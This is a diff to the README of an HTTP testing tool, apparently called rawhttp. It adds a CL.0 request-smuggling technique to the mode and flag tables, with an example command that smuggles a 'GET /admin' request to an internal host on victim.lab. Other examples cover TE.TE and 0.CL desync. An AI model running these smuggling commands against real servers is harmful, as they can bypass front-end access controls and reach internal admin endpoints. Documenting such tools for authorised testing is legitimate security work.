@@ -62,7 +62,7 @@ make fuzz-replay   # gcc + ASan: replay the seed corpus once (no clang needed)
 |------|---------|--------------|
 | **Normal** | a `URL` argument | Real HTTP/1.1 client: builds the request, frames the response (chunked / Content-Length / until-close), TLS with verification on. |
 | **Raw** | `--raw FILE --target H:P` | Sends `FILE`'s bytes **verbatim**, zero normalization. Dumps whatever comes back. |
-| **Smuggle** | `--smuggle TECH --target H:P` | Generates and sends a CL.TE / TE.CL / CL.CL / TE.TE / 0.CL desync payload. |
+| **Smuggle** | `--smuggle TECH --target H:P` | Generates and sends a CL.TE / TE.CL / CL.CL / TE.TE / 0.CL / CL.0 desync payload. |
 | **Fuzz** | `--fuzz FILE --target H:P` | Replays a mutation corpus against a template, diffs each result vs a baseline. |
 | **Scan** | `--scan-file FILE` | Fetches many URLs concurrently (pthreads), one result line each. |
 | **HTTP/2** | `--h2 --target H:P` | HTTP/2 client (TLS+ALPN `h2`, or `--h2c` cleartext). Sends one request on stream 1, decodes the response; headers go on the wire verbatim. |
@@ -180,7 +180,7 @@ rawhttp --raw req.txt --target victim.lab:80
 ## 3. Smuggle mode
 
 ```
-rawhttp --smuggle cl.te|te.cl|cl.cl|te.te|0.cl --target host:port [options]
+rawhttp --smuggle cl.te|te.cl|cl.cl|te.te|0.cl|cl.0 --target host:port [options]
 ```
 
 Generates a request-smuggling payload and sends it like raw mode. See
@@ -188,7 +188,7 @@ Generates a request-smuggling payload and sends it like raw mode. See
 
 | Flag | Meaning | Default |
 |------|---------|---------|
-| `--smuggle TECH` | `cl.te`, `te.cl`, `cl.cl`, `te.te`, or `0.cl` (case-insensitive). | — |
+| `--smuggle TECH` | `cl.te`, `te.cl`, `cl.cl`, `te.te`, `0.cl`, or `cl.0` (case-insensitive). | — |
 | `--target host:port` | Where to connect. | — |
 | `--path PATH` | Request path. | `/` |
 | `--smuggle-host H` | `Host` header value. | the `--target` host |
@@ -218,6 +218,11 @@ rawhttp --smuggle te.te --target victim.lab:80 --te-obfs tab --probe
 # 0.CL: front-end sees no body, back-end reads Content-Length. A --cl1 larger
 # than the body makes a vulnerable back-end hang waiting for bytes that never come.
 rawhttp --smuggle 0.cl --target victim.lab:80 --cl1 100 --timing
+
+# CL.0: front-end forwards the body, back-end ignores Content-Length and runs
+# the body as a standalone request. --smuggled is that full request.
+rawhttp --smuggle cl.0 --target victim.lab:80 \
+        --smuggled $'GET /admin HTTP/1.1\r\nHost: app.internal\r\n\r\n' --probe
 ```
 
 The default payloads match PortSwigger's reference bytes; see
